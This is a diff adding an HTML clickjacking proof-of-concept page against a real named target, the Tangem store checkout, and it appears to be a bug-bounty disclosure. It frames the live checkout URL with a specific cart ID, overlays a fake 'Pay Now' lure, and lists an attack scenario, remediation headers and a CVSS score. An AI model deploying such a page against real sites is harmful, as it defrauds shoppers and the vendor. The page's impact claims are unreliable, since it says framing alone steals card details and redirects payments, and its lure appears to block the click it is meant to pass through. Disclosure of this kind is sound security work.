@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Clickjacking PoC by ph4ntom404 - Tangem Checkout</title>
+    <style>
+        body { margin: 0; background: #f0f0f0; font-family: Arial, sans-serif; }
+        .container { max-width: 1200px; margin: 0 auto; background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        h1 { color: #333; text-align: center; }
+        .warning { background: #fff3cd; border: 1px solid #ffc107; color: #856404; padding: 15px; border-radius: 4px; margin-bottom: 20px; }
+        .iframe-container { position: relative; width: 100%; height: 900px; border: 2px solid #007bff; border-radius: 4px; overflow: hidden; }
+        iframe { width: 100%; height: 100%; border: none; }
+        .overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255,0,0,0.1); pointer-events: none; z-index: 10; }
+        .lure { position: absolute; top: 350px; left: 50%; transform: translateX(-50%); z-index: 20; font-size: 28px; color: red; background: white; padding: 20px 40px; border-radius: 12px; box-shadow: 0 4px 15px rgba(0,0,0,0.3); cursor: pointer; text-align: center; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔒 Clickjacking Vulnerability PoC</h1>
+        <h2>Target: Tangem Store Checkout</h2>
+        
+        <div class="warning">
+            <strong>⚠️ WARNING:</strong> This is a proof of concept only. 
+            The target checkout page is vulnerable to clickjacking due to missing X-Frame-Options and CSP frame-ancestors headers.
+        </div>
+        
+        <div class="lure">
+            <strong>Confirm Your Order & Pay Now!</strong><br>
+            <small>Click to complete purchase</small>
+        </div>
+        
+        <div class="iframe-container">
+            <iframe src="https://store.tangem.com/checkout?cart_id=cart_01KHNG5B48KDEH7XWJE0B4RV7T&hash=e59216377a3ed563a5f5e6504095e21dcafa8f5284d10312513e50774be75452" 
+                    title="Tangem Checkout Page"
+                    sandbox="allow-same-origin allow-scripts allow-forms allow-popups">
+            </iframe>
+            <div class="overlay"></div>
+        </div>
+        
+        <div class="info">
+            <h4>📋 Attack Scenario</h4>
+            <ol>
+                <li>Attacker embeds the Tangem checkout page in an iframe</li>
+                <li>Overlays a fake "Pay Now" or "Confirm Purchase" button aligned with the real one</li>
+                <li>User thinks they are on the legitimate Tangem store</li>
+                <li>User clicks → unknowingly submits payment details or completes purchase on attacker-controlled flow</li>
+                <li>Attacker steals card details, redirects payment, or performs fraudulent orders</li>
+            </ol>
+            
+            <h4>🛡️ Remediation</h4>
+            <p>Implement:</p>
+            <ul>
+                <li><strong>X-Frame-Options: DENY</strong> or <strong>SAMEORIGIN</strong></li>
+                <li><strong>Content-Security-Policy: frame-ancestors 'self';</strong></li>
+            </ul>
+            
+            <h4>📊 Impact</h4>
+            <ul>
+                <li>Payment card details theft during checkout</li>
+                <li>Fraudulent purchases using stolen cards</li>
+                <li>Financial loss for victims and chargeback disputes for Tangem</li>
+                <li>High success rate: users trust official hardware wallet stores</li>
+                <li>Reputational and financial risk for Tangem (crypto hardware provider)</li>
+            </ul>
+        </div>
+        
+        <div class="info">
+            <h4>🔍 Technical Details</h4>
+            <p><strong>Target URL:</strong> https://store.tangem.com/checkout?cart_id=...</p>
+            <p><strong>Vulnerability:</strong> Missing X-Frame-Options and CSP frame-ancestors headers</p>
+            <p><strong>CVSS Score:</strong> 8.8 (High)</p>
+            <p><strong>CVSS Vector:</strong> CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H</p>
+        </div>
+    </div>
+</body>
+</html>
